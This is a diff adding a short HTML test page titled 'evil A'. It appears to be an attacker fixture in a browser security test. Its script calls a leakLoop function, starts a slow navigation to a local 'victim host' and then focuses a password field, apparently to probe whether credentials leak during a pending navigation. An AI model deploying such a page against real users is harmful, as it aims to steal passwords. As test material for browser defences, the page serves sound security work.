@@ -1,0 +1,5 @@
+<html><body><h1>evil A</h1><script src="/form.js"></script><script>form(); leakLoop('A');
+// Start a navigation to the victim host that stays provisional, then raise the panel.
+setTimeout(function(){ location.href='http://localhost:8702/slow?t=12'; }, 300);
+setTimeout(function(){ document.getElementById('pw').focus(); }, 900);
+</script></body></html>
